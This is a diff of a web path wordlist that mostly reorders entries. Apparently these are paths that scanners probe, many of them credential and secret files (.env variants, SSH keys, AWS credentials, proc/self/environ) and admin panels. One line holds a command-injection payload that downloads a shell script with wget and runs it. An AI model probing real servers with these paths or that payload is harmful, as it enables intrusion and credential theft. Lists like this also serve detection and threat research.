@@ -62,8 +62,8 @@ storage/logs/laravel.log
 application.yml
 database.yml
 client/.env
-mcp
 config.php.bak
+mcp
 old/.env
 .kube/config
 api/.git/config
@@ -117,15 +117,13 @@ home/.env
 main/.env
 mysql.sql
 secrets.env
-sse
 debug/default/view?panel=config
 server.js
+sse
 system/.env
 test
 app_dev.php/_profiler/open?file=app/config/parameters.yml
 demo/.env
-login
-mcp/
 project/.env
 sendgrid/.env
 store/.env
@@ -141,6 +139,8 @@ base/.env
 env-config.js
 env.json
 info/
+login
+mcp/
 phpinfo/
 uploads/.env
 .env.example.php
@@ -165,7 +165,6 @@ aws.env
 bot/.env
 data/.env
 server.key
-*
 aws.yml
 back/.env
 bak/.env
@@ -174,18 +173,19 @@ credentials.xml
 docs/.env
 requirements.txt
 temp/.env
+*
 services/.env
 tmp/.env
 bedrock.env
 client_secrets.json
 crossdomain.xml
-developmentserver/metadatauploader
 download/.env
 saas/.env
 static/.env
 v3/.env
 app.log
 config.ini
+developmentserver/metadatauploader
 images/.env
 login/.env
 .env.save.1
@@ -216,7 +216,6 @@ test/
 user/.env
 .env/.env
 Application/.env
-api/mcp
 configuration.xml
 configuration.yaml
 credentials.ini
@@ -238,6 +237,7 @@ test/phpinfo/
 tests/
 tmp/
 twilio.env
+api/mcp
 geoserver/web/
 aaa9
 Bin/ScreenConnect.ClientSetup.msi?e=Access&y=Guest
@@ -624,6 +624,7 @@ proc/self/environ
 releases/.env
 wp-config.php.txt
 .env.gz
+.env.production.backup
 .env.qa
 .idea/WebServers.xml
 .ssh/id_ecdsa
@@ -644,7 +645,6 @@ redfish/v1/
 root/.aws/credentials
 sonicui/7/login/
 webui
-.env.production.backup
 .envrc
 .gitmodules
 .npmrc._default
@@ -727,6 +727,7 @@ laravel/core/.env
 lib/.env
 login.action
 logon/LogonPoint/custom.html
+metrics
 mftp
 mifs/login.jsp
 mifs/user/login.jsp
@@ -777,7 +778,6 @@ index.htm
 install.php
 login.php
 main.js
-metrics
 next.config.js
 redmine/.env
 sellers.json
@@ -929,6 +929,7 @@ graphiql
 helpdesk/WebObjects/Helpdesk.woa
 icons/sphere1.png
 images/
+images/transparentpix.gif
 index.jsp
 infra/.env
 language/en-GB/en-GB.xml
@@ -1088,7 +1089,6 @@ id_ed25519
 id_rsa.pub
 images/logo.gif
 images/logo.png
-images/transparentpix.gif
 index.plx?app=eup
 info.asp
 ise/img/rm-logo_small.png
@@ -1306,8 +1306,11 @@ service-account-credentials.json
 service_account.json
 shared/.env.dist
 shared/.env.live
+shared/.env.local
 shared/.env.prod
+shared/.env.production
 shared/.env.save
+shared/.env.stage
 shared/.env.test
 shell?cmd=cd+/tmp;wget+-O+/tmp/.i+http://127.0.0.1/css/fonts/i.sh||/bin/busybox+wget+-O+/tmp/.i+http://127.0.0.1/css/fonts/i.sh;sh+/tmp/.i||/bin/busybox+sh+/tmp/.i
 sitecore/shell/sitecore.version.xml
@@ -1774,13 +1777,10 @@ shared/.env.bak
 shared/.env.dev
 shared/.env.development
 shared/.env.example
-shared/.env.local
 shared/.env.old
 shared/.env.preprod
-shared/.env.production
 shared/.env.qa
 shared/.env.sample
-shared/.env.stage
 shared/.env.staging
 shared/.env.swp
 shared/.env.uat
